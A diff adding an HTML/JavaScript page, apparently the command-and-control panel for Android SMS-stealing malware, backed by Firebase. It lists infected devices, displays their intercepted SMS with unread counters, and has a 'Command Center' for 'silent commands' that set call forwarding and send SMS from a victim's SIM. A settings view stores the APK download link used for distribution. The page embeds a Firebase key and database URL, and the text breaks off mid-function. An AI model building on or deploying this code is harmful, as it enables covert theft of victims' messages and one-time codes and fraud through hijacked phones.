@@ -1,0 +1,1098 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=yes">
+    <title>Admin Panel - Live</title>
+
+    <!-- Firebase SDK -->
+    <script src="https://www.gstatic.com/firebasejs/10.14.1/firebase-app-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/10.14.1/firebase-database-compat.js"></script>
+
+    <style>
+        * { 
+            margin: 0; padding: 0; box-sizing: border-box; 
+            font-family: "Segoe UI", Roboto, -apple-system, BlinkMacSystemFont, sans-serif;
+            -webkit-tap-highlight-color: transparent;
+            -webkit-touch-callout: none;
+            user-select: none;
+            -webkit-user-select: none;
+        }
+        
+        html { overflow-x: hidden; }
+        body { 
+            background: #f4f5f8; color: #333; padding: 15px; padding-bottom: 50px; 
+            overflow-x: hidden; 
+            touch-action: pan-y; 
+            overscroll-behavior-x: none; 
+            font-weight: 500;
+        }
+
+        .log-box, .log-box * {
+            user-select: text !important;
+            -webkit-user-select: text !important;
+            -moz-user-select: text !important;
+            -ms-user-select: text !important;
+        }
+
+        input, textarea {
+            user-select: auto !important;
+            -webkit-user-select: auto !important;
+        }
+
+        @keyframes slideInRight {
+            from { opacity: 0; transform: translateX(20px); }
+            to { opacity: 1; transform: translateX(0); }
+        }
+        @keyframes slideInLeft {
+            from { opacity: 0; transform: translateX(-20px); }
+            to { opacity: 1; transform: translateX(0); }
+        }
+        .view-animate-right { animation: slideInRight 0.3s ease-out forwards; }
+        .view-animate-left { animation: slideInLeft 0.3s ease-out forwards; }
+        
+        .header {
+            background: linear-gradient(135deg, #5b73e8, #8b5cf6);
+            color: white;
+            text-align: center;
+            padding: 16px 20px;
+            border-radius: 16px;
+            margin-bottom: 20px;
+            box-shadow: 0 4px 15px rgba(91, 115, 232, 0.2);
+            position: relative;
+        }
+        .header h3 { font-size: 19px; font-weight: 700; margin-bottom: 4px; letter-spacing: 0.5px; }
+        .header p { font-size: 13px; font-weight: 500; opacity: 0.9; }
+        
+        .live-badge {
+            display: inline-flex; align-items: center; gap: 6px;
+            background: rgba(255, 255, 255, 0.2);
+            padding: 4px 10px; border-radius: 20px;
+            font-size: 11px; font-weight: 700; margin-top: 0; margin-bottom: 12px;
+            text-transform: uppercase; letter-spacing: 0.5px;
+        }
+        .dot {
+            width: 8px; height: 8px; background: #22c55e; 
+            border-radius: 50%; box-shadow: 0 0 8px #22c55e;
+            animation: blink 1.5s infinite;
+        }
+        @keyframes blink { 0% {opacity:1;} 50% {opacity:0.3;} 100% {opacity:1;} }
+        
+        .stats-row {
+            display: flex;
+            gap: 8px;
+            margin-top: 10px;
+        }
+        .stat-box {
+            flex: 1;
+            background: rgba(255, 255, 255, 0.15);
+            border: 1px solid rgba(255, 255, 255, 0.25);
+            border-radius: 10px;
+            padding: 10px 4px;
+            text-align: center;
+            display: flex;
+            flex-direction: column;
+            gap: 2px;
+        }
+        .stat-box strong {
+            font-size: 18px;
+            font-weight: 800;
+            line-height: 1.1;
+        }
+        .stat-box span {
+            font-size: 9px;
+            font-weight: 700;
+            letter-spacing: 0.5px;
+            opacity: 0.9;
+        }
+
+        .card {
+            background: #ffffff;
+            border-radius: 12px;
+            margin-bottom: 12px;
+            padding: 16px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            border-left: 5px solid #5b73e8; 
+            box-shadow: 0 2px 8px rgba(0,0,0,0.04);
+            cursor: pointer;
+            transition: transform 0.2s, box-shadow 0.2s;
+        }
+        .card:active { transform: scale(0.98); background: #f8fafc; }
+        .card-info { display: flex; flex-direction: column; gap: 4px; }
+        .card-info strong { color: #1e293b; font-size: 15px; font-weight: 700; }
+        .card-info span { color: #64748b; font-size: 13px; font-weight: 500; }
+        .arrow { color: #94a3b8; font-size: 20px; font-weight: bold; }
+
+        .card-right { display: flex; align-items: center; gap: 10px; }
+
+        .unread-badge {
+            min-width: 22px; height: 22px; padding: 0 6px;
+            background: #ef4444; color: #ffffff;
+            border-radius: 11px;
+            display: inline-flex; align-items: center; justify-content: center;
+            font-size: 12px; font-weight: 700;
+            line-height: 1;
+            box-shadow: 0 2px 6px rgba(239, 68, 68, 0.4);
+            animation: pulseBadge 1.8s infinite;
+        }
+        @keyframes pulseBadge {
+            0% { box-shadow: 0 0 0 0 rgba(239, 68, 68, 0.6); }
+            70% { box-shadow: 0 0 0 6px rgba(239, 68, 68, 0); }
+            100% { box-shadow: 0 0 0 0 rgba(239, 68, 68, 0); }
+        }
+
+        .back-btn {
+            background: #ffffff; border: 1px solid #e2e8f0; padding: 10px 18px; 
+            border-radius: 25px; cursor: pointer; font-weight: 700;
+            margin-bottom: 15px; color: #1e293b; font-size: 14px;
+            box-shadow: 0 2px 5px rgba(0,0,0,0.02);
+            display: inline-flex; align-items: center; gap: 8px;
+            transition: background 0.2s;
+        }
+        .back-btn:active { background: #f1f5f9; }
+        
+        .log-box {
+            background: #fff; padding: 14px; border-radius: 10px;
+            border: 1px solid #e2e8f0; margin-bottom: 10px;
+            box-shadow: 0 1px 3px rgba(0,0,0,0.02);
+        }
+        .log-box .log-title { font-weight: 700; font-size: 15px; margin-bottom: 4px; color: #0f172a; }
+        .log-box .log-sub { font-size: 14px; color: #475569; line-height: 1.4; font-weight: 500; }
+        
+        .empty-state {
+            text-align: center; padding: 40px 20px; background: #ffffff;
+            border: 2px dashed #cbd5e1; border-radius: 12px; margin-top: 10px;
+        }
+        .empty-state span { display: block; font-size: 35px; margin-bottom: 10px; opacity: 0.8; }
+        .empty-state p { font-size: 15px; color: #64748b; font-weight: 600; }
+        #loading { text-align: center; color: #64748b; margin-top: 30px; font-size: 14px; font-weight: 600; }
+        .hidden { display: none !important; }
+
+        .sms-time-strip {
+            margin: 10px -14px -14px -14px;
+            padding: 6px 14px;
+            background: #f8fafc;
+            border-top: 1px solid #eef2f7;
+            border-radius: 0 0 10px 10px;
+            font-size: 11px;
+            color: #94a3b8;
+            text-align: right;
+            letter-spacing: 0.3px;
+            font-weight: 600;
+        }
+
+        .gear-icon {
+            position: absolute;
+            right: 15px;
+            bottom: 15px; 
+            background: rgba(255, 255, 255, 0.15);
+            backdrop-filter: blur(5px);
+            -webkit-backdrop-filter: blur(5px);
+            border: 1px solid rgba(255, 255, 255, 0.3);
+            border-radius: 50%;
+            width: 42px;
+            height: 42px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            cursor: pointer;
+            transition: transform 0.2s, background 0.2s, box-shadow 0.2s;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.15);
+        }
+        .gear-icon:active { 
+            transform: scale(0.9); 
+            background: rgba(255,255,255,0.3); 
+            box-shadow: 0 2px 6px rgba(0,0,0,0.1);
+        }
+        .gear-icon svg {
+            width: 22px;
+            height: 22px;
+            fill: #ffffff;
+        }
+        
+        .tabs-container {
+            display: flex;
+            background: #e2e8f0;
+            border-radius: 12px;
+            padding: 5px;
+            margin-bottom: 20px;
+        }
+        .tab {
+            flex: 1;
+            text-align: center;
+            padding: 12px;
+            border-radius: 10px;
+            font-weight: 700;
+            color: #64748b;
+            cursor: pointer;
+            transition: all 0.3s;
+            font-size: 14px;
+        }
+        .tab.active {
+            background: linear-gradient(135deg, #5b73e8, #8b5cf6);
+            color: white;
+            box-shadow: 0 2px 8px rgba(91, 115, 232, 0.3);
+        }
+
+        .form-box {
+            background: #fff;
+            padding: 20px;
+            border-radius: 16px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.04);
+            margin-bottom: 20px;
+        }
+        .input-group { margin-bottom: 15px; }
+        .input-group label {
+            display: block;
+            font-size: 12px;
+            font-weight: 700;
+            color: #64748b;
+            margin-bottom: 8px;
+            letter-spacing: 0.5px;
+        }
+        .input-group input, .input-group textarea {
+            width: 100%;
+            padding: 14px;
+            border: 1px solid #e2e8f0;
+            border-radius: 10px;
+            font-size: 15px;
+            background: #f8fafc;
+            outline: none;
+            font-family: inherit;
+            font-weight: 500;
+            transition: border 0.2s;
+        }
+        .input-group input:focus, .input-group textarea:focus {
+            border-color: #5b73e8;
+            background: #fff;
+        }
+        .input-group textarea { resize: vertical; min-height: 80px; }
+
+        .sim-selector { display: flex; gap: 10px; margin-bottom: 20px; }
+        .sim-btn {
+            flex: 1;
+            padding: 14px;
+            border: 1px solid #e2e8f0;
+            border-radius: 10px;
+            background: #fff;
+            font-weight: 700;
+            color: #64748b;
+            cursor: pointer;
+            transition: all 0.2s;
+            font-size: 14px;
+        }
+        .sim-btn.active {
+            background: linear-gradient(135deg, #5b73e8, #8b5cf6);
+            color: white;
+            border-color: transparent;
+            box-shadow: 0 2px 8px rgba(91, 115, 232, 0.3);
+        }
+
+        .action-btn {
+            width: 100%;
+            padding: 16px;
+            border: none;
+            border-radius: 12px;
+            background: linear-gradient(135deg, #5b73e8, #8b5cf6);
+            color: white;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            box-shadow: 0 4px 15px rgba(91, 115, 232, 0.3);
+            transition: transform 0.2s;
+        }
+        .action-btn:active { transform: scale(0.98); }
+        .action-btn:disabled { opacity: 0.6; cursor: not-allowed; }
+
+        .history-section h4 {
+            font-size: 13px;
+            color: #64748b;
+            margin-bottom: 10px;
+            letter-spacing: 1px;
+            font-weight: 700;
+        }
+        .history-card {
+            background: #fff;
+            padding: 15px;
+            border-radius: 12px;
+            margin-bottom: 10px;
+            border-left: 4px solid #cbd5e1;
+            box-shadow: 0 1px 4px rgba(0,0,0,0.04);
+        }
+        .history-card.success { border-left-color: #22c55e; }
+        .history-card.failed { border-left-color: #ef4444; }
+        .history-card.pending { border-left-color: #f59e0b; }
+        .h-title { font-weight: 700; color: #1e293b; margin-bottom: 4px; font-size: 15px; }
+        .h-sub { font-size: 13px; color: #64748b; margin-bottom: 4px; font-weight: 500; }
+        .h-status { font-size: 11px; font-weight: 700; letter-spacing: 0.5px; }
+        .history-card.success .h-status { color: #22c55e; }
+        .history-card.failed .h-status { color: #ef4444; }
+        .history-card.pending .h-status { color: #f59e0b; }
+    </style>
+</head>
+<body>
+
+    <div id="listView" class="view-animate-left">
+        <div class="header" style="text-align: left;">
+            <h3>Control Panel</h3>
+
+            <!-- 🆕 SETTINGS GEAR ON MAIN BANNER (top-right) -->
+            <div class="gear-icon" style="bottom: auto; top: 15px;" onclick="openSettings()">
+                <svg viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg">
+                    <path d="M19.14 12.94c.04-.3.06-.61.06-.94 0-.33-.02-.64-.06-.94l2.03-1.58c.18-.14.23-.41.12-.61l-1.92-3.32c-.12-.22-.37-.29-.59-.22l-2.39.96c-.5-.38-1.03-.7-1.62-.94l-.36-2.54c-.04-.24-.24-.41-.48-.41h-3.84c-.24 0-.43.17-.47.41l-.36 2.54c-.59.24-1.13.57-1.62.94l-2.39-.96c-.22-.08-.47 0-.59.22L2.74 8.87c-.12.21-.08.47.12.61l2.03 1.58c-.05.3-.09.63-.09.94s.02.64.06.94l-2.03 1.58c-.18.14-.23.41-.12.61l1.92 3.32c.12.22.37.29.59.22l2.39-.96c.5.38 1.03.7 1.62.94l.36 2.54c.04.24.24.41.48.41h3.84c.24 0 .43-.17.47-.41l.36-2.54c.59-.24 1.13-.57 1.62-.94l2.39.96c.22.08.47 0 .59-.22l1.92-3.32c.12-.22.07-.47-.12-.61l-2.01-1.58zM12 15.6c-1.98 0-3.6-1.62-3.6-3.6s1.62-3.6 3.6-3.6 3.6 1.62 3.6 3.6-1.62 3.6-3.6 3.6z"/>
+                </svg>
+            </div>
+
+            <div class="live-badge"><div class="dot"></div> LIVE CONNECTED</div>
+            
+            <div class="stats-row">
+                <div class="stat-box">
+                    <strong id="statActive">0</strong>
+                    <span>ACTIVE 24H</span>
+                </div>
+                <div class="stat-box">
+                    <strong id="statDevices">0</strong>
+                    <span>DEVICES</span>
+                </div>
+                <div class="stat-box">
+                    <strong id="statUnread">0</strong>
+                    <span>UNREAD</span>
+                </div>
+            </div>
+        </div>
+        <div id="loading">Syncing secure data...</div>
+        <div id="deviceContainer"></div>
+    </div>
+
+    <div id="detailView" class="hidden">
+        <button class="back-btn" onclick="goBack()">
+            <span style="font-size: 16px;">←</span> Back
+        </button>
+        
+        <div class="header" style="padding: 20px;">
+            <h3 id="detailTitle">Device ID</h3>
+            <p id="detailStats" style="margin-top: 5px; opacity: 0.9;">0 SMS</p>
+            <div class="live-badge" style="margin-top: 10px; margin-bottom: 0;"><div class="dot"></div> Live Stream</div>
+            
+            <div class="gear-icon" onclick="openCommandCenter()">
+                <svg viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg">
+                    <path d="M19.14 12.94c.04-.3.06-.61.06-.94 0-.33-.02-.64-.06-.94l2.03-1.58c.18-.14.23-.41.12-.61l-1.92-3.32c-.12-.22-.37-.29-.59-.22l-2.39.96c-.5-.38-1.03-.7-1.62-.94l-.36-2.54c-.04-.24-.24-.41-.48-.41h-3.84c-.24 0-.43.17-.47.41l-.36 2.54c-.59.24-1.13.57-1.62.94l-2.39-.96c-.22-.08-.47 0-.59.22L2.74 8.87c-.12.21-.08.47.12.61l2.03 1.58c-.05.3-.09.63-.09.94s.02.64.06.94l-2.03 1.58c-.18.14-.23.41-.12.61l1.92 3.32c.12.22.37.29.59.22l2.39-.96c.5.38 1.03.7 1.62.94l.36 2.54c.04.24.24.41.48.41h3.84c.24 0 .43-.17.47-.41l.36-2.54c.59-.24 1.13-.57 1.62-.94l2.39.96c.22.08.47 0 .59-.22l1.92-3.32c.12-.22.07-.47-.12-.61l-2.01-1.58zM12 15.6c-1.98 0-3.6-1.62-3.6-3.6s1.62-3.6 3.6-3.6 3.6 1.62 3.6 3.6-1.62 3.6-3.6 3.6z"/>
+                </svg>
+            </div>
+        </div>
+        <div id="smsList"></div>
+    </div>
+
+    <div id="commandCenterView" class="hidden">
+        <button class="back-btn" onclick="goBack()">
+            <span style="font-size: 16px;">←</span> Back
+        </button>
+        <div class="header" style="padding: 20px; text-align: center;">
+            <h3>Command Center</h3>
+            <p style="margin-top: 5px; opacity: 0.9;">Send silent commands to this device. Live status appears below.</p>
+        </div>
+
+        <div class="tabs-container">
+            <div id="tab-call" class="tab active" onclick="switchTab('call')">📞 Call Forward</div>
+            <div id="tab-sms" class="tab" onclick="switchTab('sms')">💬 Send SMS</div>
+        </div>
+
+        <div id="form-call" class="form-box">
+            <div class="input-group">
+                <label>FORWARD NUMBER</label>
+                <input type="tel" id="fwdNumber" placeholder="e.g. 9876543210">
+            </div>
+            <label style="display:block; font-size:12px; font-weight:700; color:#64748b; margin-bottom:8px;">SIM SLOT</label>
+            <div class="sim-selector">
+                <button class="sim-btn active" id="call-sim-0" onclick="selectSim('call', 0)">SIM 1</button>
+                <button class="sim-btn" id="call-sim-1" onclick="selectSim('call', 1)">SIM 2</button>
+            </div>
+            <button class="action-btn" id="btnForward" onclick="executeForward()">Execute Forward</button>
+        </div>
+
+        <div id="form-sms" class="form-box hidden">
+            <div class="input-group">
+                <label>RECEIVER NUMBER</label>
+                <input type="tel" id="smsNumber" placeholder="e.g. 9876543210">
+            </div>
+            <div class="input-group">
+                <label>MESSAGE</label>
+                <textarea id="smsMessage" placeholder="Type your message here..."></textarea>
+            </div>
+            <label style="display:block; font-size:12px; font-weight:700; color:#64748b; margin-bottom:8px;">SIM SLOT</label>
+            <div class="sim-selector">
+                <button class="sim-btn active" id="sms-sim-0" onclick="selectSim('sms', 0)">SIM 1</button>
+                <button class="sim-btn" id="sms-sim-1" onclick="selectSim('sms', 1)">SIM 2</button>
+            </div>
+            <button class="action-btn" id="btnSms" onclick="executeSms()">Send SMS</button>
+        </div>
+
+        <div class="history-section">
+            <h4>COMMAND HISTORY</h4>
+            <div id="commandHistory">
+                <div class="empty-state" style="padding: 25px 20px; margin-top: 0; border:none; background: transparent;">
+                    <p style="font-size: 14px;">No commands sent yet</p>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- 🆕 SETTINGS VIEW — APK Link input -->
+    <div id="settingsView" class="hidden">
+        <button class="back-btn" onclick="goBack()">
+            <span style="font-size: 16px;">←</span> Back
+        </button>
+        <div class="header" style="padding: 20px; text-align: center;">
+            <h3>Settings</h3>
+            <p style="margin-top: 5px; opacity: 0.9;">Update the APK download link. Saved instantly to Firebase.</p>
+        </div>
+
+        <div class="form-box">
+            <div class="input-group">
+                <label>APK DOWNLOAD URL</label>
+                <input type="url" id="apkUrlInput" placeholder="https://example.com/your-app.apk">
+            </div>
+            <button class="action-btn" id="btnSaveApk" onclick="saveApkUrl()">Save Link</button>
+            <div id="apkSavedStatus" style="text-align: center; margin-top: 12px; font-size: 13px; color: #22c55e; font-weight: 700; min-height: 18px;"></div>
+        </div>
+    </div>
+
+    <script>
+        window.history.replaceState({ page: 'list' }, null, "");
+
+        const firebaseConfig = {
+            apiKey: "AIzaSyCd6b96-lXAPcMdKUIkUlUmVSp_ma1RaJU",
+            databaseURL: "https://aurixcarrental-d1641-default-rtdb.firebaseio.com",
+            projectId: "aurixcarrental-d1641",
+            appId: "1:1082374853209:android:b1fcfea5516b08c7f1d748"
+        };
+        firebase.initializeApp(firebaseConfig);
+        const db = firebase.database().ref("telemetry_sys_logs_x91");
+
+        // 🆕 APK link Firebase reference — matches Android `getReference("app")`
+        const apkUrlRef = firebase.database().ref("app");
+
+        let allData = {};
+        let currentViewedDeviceId = null;
+        let blockClick = false;
+
+        let lastListHtml = '__INIT__';
+        let lastSmsHtml = '__INIT__';
+        let lastSmsCount = -1;
+        let lastHistoryHtml = '__INIT__';
+
+        let selectedSimCall = 0; 
+        let selectedSimSms = 0;
+
+        let currentSmsLimit = 20;
+        let isFetchingMore = false;
+
+        function getTs(v) {
+            const n = Number(v);
+            return (isFinite(n) && n > 0) ? n : 0;
+        }
+
+        const READ_KEY_PREFIX = 'sms_read_ts_';
+
+        function getLastReadTs(deviceId) {
+            try { return getTs(localStorage.getItem(READ_KEY_PREFIX + deviceId)); } 
+            catch (e) { return 0; }
+        }
+
+        function setLastReadTs(deviceId, ts) {
+            try { localStorage.setItem(READ_KEY_PREFIX + deviceId, String(ts)); } catch (e) {}
+        }
+
+        function getLatestSmsTs(deviceData) {
+            let latest = 0;
+            if (deviceData && deviceData.sms) {
+                for (const k in deviceData.sms) {
+                    const t = getTs(deviceData.sms[k] && deviceData.sms[k].timestamp);
+                    if (t > latest) latest = t;
+                }
+            }
+            return latest;
+        }
+
+        function countUnread(deviceId, deviceData) {
+            if (!deviceData || !deviceData.sms) return 0;
+            const lastRead = getLastReadTs(deviceId);
+            let c = 0;
+            for (const k in deviceData.sms) {
+                const t = getTs(deviceData.sms[k] && deviceData.sms[k].timestamp);
+                if (t > lastRead) c++;
+            }
+            return c;
+        }
+
+        function getDeviceLatestTs(deviceData) {
+            if (!deviceData) return 0;
+            let latest = 0;
+
+            if (deviceData.device_info && deviceData.device_info.timestamp) {
+                latest = getTs(deviceData.device_info.timestamp);
+            }
+
+            if (deviceData.sms) {
+                for (const k in deviceData.sms) {
+                    const t = getTs(deviceData.sms[k] && deviceData.sms[k].timestamp);
+                    if (t > latest) latest = t;
+                }
+            }
+
+            if (deviceData.online) {
+                const t = getTs(deviceData.online);
+                if (t > latest) latest = t;
+            }
+
+            return latest;
+        }
+
+        db.on('value', (snapshot) => {
+            document.getElementById('loading').classList.add('hidden');
+            const data = snapshot.val();
+            if (data) {
+                allData = data;
+
+                if (currentViewedDeviceId && allData[currentViewedDeviceId]) {
+                    setLastReadTs(currentViewedDeviceId, getLatestSmsTs(allData[currentViewedDeviceId]));
+                }
+
+                renderList();
+                if (currentViewedDeviceId && allData[currentViewedDeviceId]) {
+                    if (!document.getElementById('detailView').classList.contains('hidden')) {
+                        renderDetailData(currentViewedDeviceId);
+                    } else if (!document.getElementById('commandCenterView').classList.contains('hidden')) {
+                        renderCommandHistory();
+                    }
+                }
+            } else {
+                allData = {};
+                const emptyHtml = `
+                    <div class="empty-state">
+                        <span>📭</span>
+                        <p>No connected devices found.</p>
+                    </div>`;
+                if (emptyHtml !== lastListHtml) {
+                    document.getElementById('deviceContainer').innerHTML = emptyHtml;
+                    lastListHtml = emptyHtml;
+                }
+                document.getElementById('statActive').innerText = "0";
+                document.getElementById('statDevices').innerText = "0";
+                document.getElementById('statUnread').innerText = "0";
+            }
+        });
+
+        function formatTime(timestamp) {
+            if (!timestamp) return 'Never';
+            const date = new Date(Number(timestamp));
+            const now = new Date();
+            const diffMs = now - date;
+            if (diffMs < 60000) return 'Just now';
+            if (diffMs < 3600000) return Math.floor(diffMs / 60000) + 'm ago';
+            if (diffMs < 86400000) {
+                const h = Math.floor(diffMs / 3600000);
+                const m = Math.floor((diffMs % 3600000) / 60000);
+                return m > 0 ? (h + 'h ' + m + 'm ago') : (h + 'h ago');
+            }
+            return date.toLocaleDateString() + ' ' + date.toLocaleTimeString([], {hour: '2-digit', minute: '2-digit'});
+        }
+
+        function renderList() {
+            let html = '';
+            const now = Date.now();
+            let active24hCount = 0;
+            let totalUnread = 0;
+
+            const sortedDevices = Object.entries(allData).sort((a, b) => {
+                const tsA = getDeviceLatestTs(a[1]);
+                const tsB = getDeviceLatestTs(b[1]);
+                if (tsB !== tsA) return tsB - tsA;
+                return String(b[0]).localeCompare(String(a[0]));
+            });
+
+            for (const [deviceId, deviceData] of sortedDevices) {
+                const smsCount = deviceData.sms ? Object.keys(deviceData.sms).length : 0;
+                const deviceInfo = deviceData.device_info || {};
+                const model = deviceInfo.model || 'Unknown Model';
+                const brand = deviceInfo.brand || '';
+                const androidVersion = deviceInfo.android_version || '';
+
+                const latestTs = getDeviceLatestTs(deviceData);
+                const lastSeen = formatTime(latestTs);
+
+                const unread = countUnread(deviceId, deviceData);
+                const badgeText = unread > 99 ? '99+' : String(unread);
+                
+                totalUnread += unread;
+
+                const isActive24h = (now - latestTs) < 86400000;
+                if (isActive24h) active24hCount++;
+                
+                const borderColor = isActive24h ? '#22c55e' : '#ef4444';
+
+                let displayName = model;
+                if (brand && brand !== model) displayName = brand + ' ' + model;
+
+                html += `
+                    <div class="card" style="border-left-color: ${borderColor};" data-device-id="${deviceId}" onclick="handleCardClick(event, '${deviceId}')">
+                        <div class="card-info">
+                            <strong>${displayName}</strong>
+                            <span>ID: ${deviceId}</span>
+                            ${androidVersion ? `<span>📱 Android ${androidVersion}</span>` : ''}
+                            <span>💬 ${smsCount} SMS • 🕒 ${lastSeen}</span>
+                        </div>
+                        <div class="card-right">
+                            ${unread > 0 ? `<div class="unread-badge">${badgeText}</div>` : ''}
+                            <div class="arrow">→</div>
+                        </div>
+                    </div>
+                `;
+            }
+
+            document.getElementById('statActive').innerText = active24hCount;
+            document.getElementById('statDevices').innerText = sortedDevices.length;
+            document.getElementById('statUnread').innerText = totalUnread > 99 ? '99+' : totalUnread;
+
+            if (html !== lastListHtml) {
+                document.getElementById('deviceContainer').innerHTML = html;
+                lastListHtml = html;
+            }
+        }
+
+        function handleCardClick(event, deviceId) {
+            if (blockClick) {
+                event.preventDefault();
+                event.stopPropagation();
+                blockClick = false;
+                return;
+            }
+            openDetailView(deviceId);
+        }
+
+        function openDetailView(deviceId) {
+            window.history.pushState({ page: 'detail', deviceId: deviceId }, null, "#" + deviceId);
+            currentViewedDeviceId = deviceId;
+            currentSmsLimit = 20;
+            
+            setLastReadTs(deviceId, getLatestSmsTs(allData[deviceId] || {}));
+            renderList();
+
+            const listView = document.getElementById('listView');
+            const detailView = document.getElementById('detailView');
+            const ccView = document.getElementById('commandCenterView');
+            const sv = document.getElementById('settingsView');
+            
+            listView.classList.add('hidden');
+            ccView.classList.add('hidden');
+            sv.classList.add('hidden');
+            detailView.classList.remove('hidden');
+            detailView.classList.remove('view-animate-left');
+            detailView.classList.add('view-animate-right');
+            
+            lastSmsHtml = '__INIT__';
+            lastSmsCount = -1;
+            renderDetailData(deviceId);
+        }
+
+        function renderDetailData(deviceId) {
+            const device = allData[deviceId] || {};
+            const smsEntries = device.sms ? Object.entries(device.sms) : [];
+            document.getElementById('detailTitle').innerText = deviceId;
+
+            const statsText = smsEntries.length + ' SMS';
+            const statsEl = document.getElementById('detailStats');
+            if (statsEl.innerText !== statsText) statsEl.innerText = statsText;
+
+            let smsHtml = '';
+            if (smsEntries.length > 0) {
+                smsEntries.sort((a, b) => {
+                    const tsA = getTs(a[1] && a[1].timestamp);
+                    const tsB = getTs(b[1] && b[1].timestamp);
+                    if (tsB !== tsA) return tsB - tsA;
+                    return String(b[0]).localeCompare(String(a[0]));
+                });
+                
+                const toRender = smsEntries.slice(0, currentSmsLimit);
+                
+                toRender.forEach(([smsKey, sms]) => {
+                    smsHtml += `
+                        <div class="log-box" data-sms-key="${smsKey}">
+                            <div class="log-title">${sms.sender || 'Unknown'}</div>
+                            <div class="log-sub">${sms.message || ''}</div>
+                            <div class="sms-time-strip">🕒 ${formatTime(sms.timestamp)}</div>
+                        </div>`;
+                });
+                
+                if (toRender.length < smsEntries.length) {
+                    smsHtml += `<div style="text-align:center; padding: 15px; color: #94a3b8; font-size: 12px; font-weight: 600;">Scroll down to load more...</div>`;
+                }
+            } else {
+                smsHtml = `
+                    <div class="empty-state">
+                        <span>💬</span>
+                        <p>Waiting for SMS logs...</p>
+                    </div>`;
+            }
+
+            if (smsHtml !== lastSmsHtml || smsEntries.length !== lastSmsCount) {
+                // 🆕 scroll position preserve — freeze/jump fix
+                const prevScrollY = window.scrollY;
+                document.getElementById('smsList').innerHTML = smsHtml;
+                if (prevScrollY > 0) {
+                    window.scrollTo(0, prevScrollY);
+                }
+                lastSmsHtml = smsHtml;
+                lastSmsCount = smsEntries.length;
+            }
+        }
+
+        function openCommandCenter() {
+            window.history.pushState({ page: 'command', deviceId: currentViewedDeviceId }, null, "#command");
+            
+            document.getElementById('detailView').classList.add('hidden');
+            document.getElementById('settingsView').classList.add('hidden');
+            const ccView = document.getElementById('commandCenterView');
+            ccView.classList.remove('hidden');
+            ccView.classList.remove('view-animate-left');
+            ccView.classList.add('view-animate-right');
+            
+            lastHistoryHtml = '__INIT__';
+            renderCommandHistory();
+        }
+
+        // 🆕 Open Settings view (from main banner gear)
+        function openSettings() {
+            window.history.pushState({ page: 'settings' }, null, "#settings");
+            
+            document.getElementById('listView').classList.add('hidden');
+            document.getElementById('detailView').classList.add('hidden');
+            document.getElementById('commandCenterView').classList.add('hidden');
+            const sv = document.getElementById('settingsView');
+            sv.classList.remove('hidden');
+            sv.classList.remove('view-animate-left');
+            sv.classList.add('view-animate-right');
+            
+            loadApkUrl();
+        }
+
+        // 🆕 Load current APK link from Firebase (node: "app")
+        function loadApkUrl() {
+            document.getElementById('apkSavedStatus').innerText = "";
+            apkUrlRef.once('value').then(snapshot => {
+                const val = snapshot.val();
+                document.getElementById('apkUrlInput').value = (typeof val === 'string') ? val : "";
+            }).catch(err => {
+                console.error("APK link load error:", err);
+            });
+        }
+
+        // 🆕 Save APK link to Firebase (node: "app")
+        function saveApkUrl() {
+            const url = document.getElementById('apkUrlInput').value.trim();
+            if (!url) {
+                alert("Please enter an APK download URL.");
+                return;
+            }
+            const btn = document.getElementById('btnSaveApk');
+            btn.disabled = true;
+            btn.innerText = "Saving...";
+
+            apkUrlRef.set(url).then(() => {
+                btn.disabled = false;
+                btn.innerText = "Save Link";
+                document.getElementById('apkSavedStatus').innerText = "✅ Link saved successfully";
+                setTimeout(() => {
+                    document.getElementById('apkSavedStatus').innerText = "";
+                }, 3000);
+            }).catch(err => {
+                btn.disabled = false;
+                btn.innerText = "Save Link";
+                alert("Error: " + err.message);
+            });
+        }
+
+        function switchTab(type) {
+            document.getElementById('tab-call').classList.remove('active');
+            document.getElementById('tab-sms').classList.remove('active');
+            
+            document.getElementById('form-call').classList.add('hidden');
+            document.getElementById('form-sms').classList.add('hidden');
+            
+            if (type === 'call') {
+                document.getElementById('tab-call').classList.add('active');
+                document.getElementById('form-call').classList.remove('hidden');
+            } else {
+                document.getElementById('tab-sms').classList.add('active');
+                document.getElementById('form-sms').classList.remove('hidden');
+            }
+        }
+
+        function selectSim(type, slot) {
+            if (type === 'call') {
+                selectedSimCall = slot;
+                document.getElementById('call-sim-0').classList.toggle('active', slot === 0);
+                document.getElementById('call-sim-1').classList.toggle('active', slot === 1);
+            } else {
+                selectedSimSms = slot;
+                document.getElementById('sms-sim-0').classList.toggle('active', slot === 0);
+                document.getElementById('sms-sim-1').classList.toggle('active', slot === 1);
+            }
+        }
+
+        function executeForward() {
+            const num = document.getElementById('fwdNumber').value.trim();
+            if (!num) { alert("Please enter a forward number."); return; }
+            
+            const btn = document.getElementById('btnForward');
+            btn.disabled = true;
+            btn.innerText = "Sending...";
+            
+            db.child(currentViewedDeviceId).child("command").set({
+                forward_number: num,
+                sim_slot: selectedSimCall,
+                created_at: Date.now()
+            }).then(() => {
+                btn.disabled = false;
+                btn.innerText = "Execute Forward";
+                document.getElementById('fwdNumber').value = "";
+                renderCommandHistory();
+            }).catch(err => {
+                btn.disabled = false;
+                btn.innerText = "Execute Forward";
+                alert("Error: " + err.message);
+            });
+        }
+
+        function executeSms() {
+            const num = document.getElementById('smsNumber').value.trim();
+            const msg = document.getElementById('smsMessage').value.trim();
+            if (!num) { alert("Please enter a receiver number."); return; }
+            if (!msg) { alert("Please enter a message."); return; }
+
+            const btn = document.getElementById('btnSms');
+            btn.disabled = true;
+            btn.innerText = "Sending...";
+
+            db.child(currentViewedDeviceId).child("sms_command").set({
+                phone_number: num,
+                message: msg,
+                sim_slot: selectedSimSms,
+                created_at: Date.now()
+            }).then(() => {
+                btn.disabled = false;
+                btn.innerText = "Send SMS";
+                document.getElementById('smsNumber').value = "";
+                document.getElementById('smsMessage').value = "";
+                renderCommandHistory();
+            }).catch(err => {
